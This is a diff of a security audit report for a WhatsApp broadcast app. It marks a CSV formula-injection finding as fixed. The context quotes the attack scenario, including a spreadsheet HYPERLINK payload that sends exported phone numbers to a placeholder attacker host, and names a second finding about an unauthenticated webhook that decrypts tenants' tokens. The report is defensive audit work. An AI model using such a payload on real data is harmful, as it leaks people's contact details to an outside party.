@@ -22,6 +22,7 @@ No path was found by which one account can read or change another account's data
 - **Scenario:** Anyone who messages the business sets their WhatsApp profile name to `=HYPERLINK("https://attacker.example/?d="&B2,"Open")`. That becomes the contact name. A user exports the broadcast results and opens the file in Excel. The cell runs as a formula and can send other cells, such as phone numbers, to the attacker. Quoting does not stop this.
 - **Fix:** In `escape`, prefix `'` to any value that starts with `=`, `@`, tab or CR, and to values starting with `+` or `-` that are not plain numbers or phone numbers.
 - **Verified.** Not tested in a spreadsheet.
+- **Fixed** in d7a8774 and the commit that added this line (`src/lib/csv/escape.ts`), which also covers cells that start after `;`, tab or newline, and full-width signs. Still not tested in a spreadsheet.
 
 ### M2. Unauthenticated webhook verification decrypts every tenant's token
 - **Where:** `src/app/api/whatsapp/webhook/route.ts:181-209`.
